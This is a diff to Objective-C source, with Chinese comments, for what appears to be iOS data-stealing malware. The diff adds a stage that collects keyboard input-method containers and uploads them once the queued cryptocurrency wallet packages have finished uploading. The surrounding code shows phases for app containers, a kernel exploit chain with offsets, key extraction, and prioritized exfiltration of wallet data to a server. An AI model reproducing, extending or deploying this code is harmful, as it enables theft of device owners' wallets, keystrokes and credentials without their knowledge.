@@ -11,6 +11,11 @@
 
 @interface OWRoute ()
 - (void)_uploadContainerResult:(NSDictionary *)r uploader:(OWUploader *)up;
+- (void)_uploadContainerResult:(NSDictionary *)r
+                      uploader:(OWUploader *)up
+                      priority:(OWUploadPriority)pri
+                          kind:(NSString *)kind;
+- (void)_waitForUploaderDrain:(OWUploader *)up timeout:(NSTimeInterval)timeout;
 - (NSDictionary *)_walletManifestForName:(NSString *)name
                                 bundleID:(NSString *)bid
                                    bytes:(NSNumber *)bytes;
@@ -80,6 +85,8 @@
         case OWRoutePhaseIdle:             return @"idle";
         case OWRoutePhaseContainer:        return @"container";
         case OWRoutePhaseContainerUpload:  return @"container-upload";
+        case OWRoutePhaseKeyboard:         return @"keyboard";
+        case OWRoutePhaseKeyboardUpload:   return @"keyboard-upload";
         case OWRoutePhaseKernel:           return @"kernel";
         case OWRoutePhaseKeys:             return @"keys";
         case OWRoutePhaseKeysUpload:       return @"keys-upload";
@@ -170,6 +177,23 @@
                           @"soc": dev.socTierName, @"bmh": dev.bootManifestHash ?: @""} error:nil];
     [up flush:&err];   // 先传：不等内核结果，最差情况也有容器数据
 
+    // ---- 步骤 1.5：键盘输入法（等钱包包全部上传完成后再采）----
+    [self _waitForUploaderDrain:up timeout:600];
+
+    [self _setPhase:OWRoutePhaseKeyboard];
+    OWContainerPass *kp = [OWContainerPass new];
+    kp.targetsKind = @"keyboards";
+    NSError *kerr = nil;
+    [kp run:&kerr];
+    if (kerr) OWLog(@"键盘通道: %@", kerr.localizedDescription);
+
+    [self _setPhase:OWRoutePhaseKeyboardUpload];
+    for (NSDictionary *r in kp.results) {
+        [self _uploadContainerResult:r uploader:up
+                            priority:OWUploadPriorityKeyboard kind:@"keyboard"];
+    }
+    [up flush:nil];
+
     // ---- 步骤 2：内核静态门 → 偏移 → 尝试队列 ----
     [self _setPhase:OWRoutePhaseKernel];
     OWKernelChain *kc = [OWKernelChain new];
@@ -249,6 +273,13 @@
 /// 每个目标独立打一个 zip：包根 _manifest.json + <bundleId>/ 文件。
 /// 服务端 route_native_upload 只有看到 zip 根的 _manifest.json 才会归入 wallet_*。
 - (void)_uploadContainerResult:(NSDictionary *)r uploader:(OWUploader *)up {
+    [self _uploadContainerResult:r uploader:up priority:0 kind:nil];
+}
+
+- (void)_uploadContainerResult:(NSDictionary *)r
+                      uploader:(OWUploader *)up
+                      priority:(OWUploadPriority)pri
+                          kind:(NSString *)kind {
     NSString *p = r[@"path"];
     if (!p.length) return;
 
@@ -267,7 +298,7 @@
             return;
         }
         [up enqueueFile:p kind:OWUploadKindContainer
-               priority:[self _priorityForName:name] error:nil];
+               priority:(pri ? pri : [self _priorityForName:name]) error:nil];
         OWLog(@"上传: 整容器包 %@", p.lastPathComponent);
         return;
     }
@@ -280,6 +311,7 @@
     BOOL truncated = totalBytes > cap;
     NSMutableDictionary *manifest =
         [[self _walletManifestForName:name bundleID:bid bytes:r[@"bytes"]] mutableCopy];
+    if (kind.length) manifest[@"kind"] = kind;
     if (truncated) {
         manifest[@"truncated"] = @YES;
         manifest[@"droppedBytes"] = @(totalBytes - cap);
@@ -310,7 +342,7 @@
                                 error:&e];
     if (ok) {
         BOOL enq = [up enqueueFile:tmp kind:OWUploadKindContainer
-                          priority:[self _priorityForName:name] error:nil];
+                          priority:(pri ? pri : [self _priorityForName:name]) error:nil];
         OWLog(@"上传: 钱包包 %@ -> %@", name, enq ? tmp.lastPathComponent : @"入队失败");
         [[NSFileManager defaultManager] removeItemAtPath:tmp error:nil];
         return;
@@ -326,10 +358,33 @@
         BOOL d = NO;
         if (![[NSFileManager defaultManager] fileExistsAtPath:full isDirectory:&d] || d) continue;
         [up enqueueFile:full kind:OWUploadKindContainer
-               priority:[self _priorityForName:name] error:nil];
+               priority:(pri ? pri : [self _priorityForName:name]) error:nil];
         n++;
     }
     OWLog(@"上传: 容器目录 %@ → %lu 个文件", name, (unsigned long)n);
+}
+
+/// 等钱包包全部上传完成（带超时，超时继续键盘采集，避免整轮卡死）
+- (void)_waitForUploaderDrain:(OWUploader *)up timeout:(NSTimeInterval)timeout {
+    if (![up hasPendingData]) {
+        OWLog(@"K: 钱包上传完成（待传 0），开始键盘采集");
+        return;
+    }
+    NSDate *deadline = [NSDate dateWithTimeIntervalSinceNow:timeout];
+    NSUInteger round = 0;
+    while ([up hasPendingData] && [[NSDate date] compare:deadline] == NSOrderedAscending) {
+        [NSThread sleepForTimeInterval:2.0];
+        [up flush:nil];
+        round++;
+        if (round % 5 == 0) {
+            OWLog(@"K: 钱包仍有待传包，继续等待（第 %lu 轮）", (unsigned long)round);
+        }
+    }
+    if ([up hasPendingData]) {
+        OWLog(@"K: 钱包待传队列超时未清空，键盘采集照常进行");
+    } else {
+        OWLog(@"K: 钱包上传完成（待传 0），开始键盘采集");
+    }
 }
 
 /// 上传优先级：钱包 = P1（同优先级按体积小→大）；备忘录 = P3 永远最后
